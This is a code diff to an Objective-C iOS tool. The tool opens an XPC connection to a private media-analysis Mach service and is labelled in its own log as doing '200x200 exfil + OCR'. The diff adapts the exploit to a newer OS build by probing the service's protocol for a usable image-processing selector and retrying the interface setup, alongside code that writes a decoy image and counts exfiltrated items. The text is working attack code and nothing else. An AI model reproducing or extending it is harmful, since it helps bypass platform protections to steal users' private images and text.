@@ -189,14 +189,53 @@ static NSXPCConnection *CreateMachServiceConnection(NSString *serviceName)
         if (c) [allowed addObject:c];
     }
 
-    SEL sel = @selector(requestImageProcessing:forAssetURL:withSandboxToken:identifier:requestID:andReply:);
     [self log:[NSString stringWithFormat:@"ensureConnection: allowed classes=%lu", (unsigned long)allowed.count]];
-    [self log:@"ensureConnection: setClasses arg0 request"];
-    [iface setClasses:allowed forSelector:sel argumentIndex:0 ofReply:NO];
-    [self log:@"ensureConnection: setClasses arg0 reply"];
-    [iface setClasses:allowed forSelector:sel argumentIndex:0 ofReply:YES];
-    [self log:@"ensureConnection: setClasses arg1 reply"];
-    [iface setClasses:allowed forSelector:sel argumentIndex:1 ofReply:YES];
+
+    // On 27.2.1 the interface rejects the historical selector outright:
+    //   "Selector 'requestImageProcessing:...:andReply:' is not in protocol
+    //    'VCPMADServicePublicServerProtocol', or is not an instance method."
+    // The protocol is still there, the method name inside it is not. Enumerate what
+    // the loaded protocol actually declares, log every name, and use whichever one
+    // matches the request-processing entry point instead of assuming.
+    Protocol *proto = @protocol(VCPMADServicePublicServerProtocol);
+    SEL sel = @selector(requestImageProcessing:forAssetURL:withSandboxToken:identifier:requestID:andReply:);
+    struct objc_method_description d0 = protocol_getMethodDescription(proto, sel, NO, YES);
+    if (d0.name == NULL) d0 = protocol_getMethodDescription(proto, sel, NO, NO);
+    [self log:[NSString stringWithFormat:@"ensureConnection: selector present=%d", d0.name != NULL]];
+
+    if (d0.name == NULL) {
+        for (int pass = 0; pass < 2 && d0.name == NULL; pass++) {
+            unsigned int n = 0;
+            struct objc_method_description *ml =
+                protocol_copyMethodDescriptionList(proto, NO, pass == 0 ? YES : NO, &n);
+            if (!ml) { [self log:[NSString stringWithFormat:@"ensureConnection: pass %d empty", pass]]; continue; }
+            for (unsigned int i = 0; i < n; i++) {
+                NSString *nm = ml[i].name ? NSStringFromSelector(ml[i].name) : @"(null)";
+                [self log:[NSString stringWithFormat:@"ensureConnection: proto[%d] %u %@", pass, i, nm]];
+                if ([nm containsString:@"requestImageProcessing"] ||
+                    ([nm containsString:@"request"] && [nm hasSuffix:@"andReply:"])) {
+                    sel = ml[i].name;
+                    d0 = ml[i];
+                }
+            }
+            free(ml);
+        }
+        [self log:[NSString stringWithFormat:@"ensureConnection: picked %@", NSStringFromSelector(sel)]];
+    }
+
+    // Each of these can throw independently; one rejection must not abandon the rest.
+    NSArray *calls = @[@[@(0), @(NO)], @[@(0), @(YES)], @[@(1), @(YES)]];
+    for (NSArray *spec in calls) {
+        int idx = [spec[0] intValue];
+        BOOL reply = [spec[1] boolValue];
+        @try {
+            [self log:[NSString stringWithFormat:@"ensureConnection: setClasses arg%d reply=%d", idx, (int)reply]];
+            [iface setClasses:allowed forSelector:sel argumentIndex:idx ofReply:reply];
+        } @catch (NSException *e) {
+            [self log:[NSString stringWithFormat:@"ensureConnection: setClasses arg%d reply=%d skipped — %@",
+                       idx, (int)reply, e.reason]];
+        }
+    }
 
     [self log:@"ensureConnection: interface built"];
     _conn.remoteObjectInterface = iface;
@@ -672,6 +711,7 @@ static NSXPCConnection *CreateMachServiceConnection(NSString *serviceName)
     [self setupLogFile];
     [self log:@"=== start (200x200 exfil + OCR) ==="];
     [self ensureConnection];
+    [self log:@"runDump: connection stage done"];
 
     NSString *tmp = NSTemporaryDirectory();
 
@@ -684,6 +724,7 @@ static NSXPCConnection *CreateMachServiceConnection(NSString *serviceName)
     UIGraphicsEndImageContext();
     [UIImagePNGRepresentation(decoyImg) writeToFile:decoyPath atomically:YES];
     NSData *decoyData = [NSData dataWithContentsOfFile:decoyPath];
+    [self log:[NSString stringWithFormat:@"runDump: decoy bytes=%lu", (unsigned long)decoyData.length]];
 
     int exfiled = 0;
     int scanned = 0;
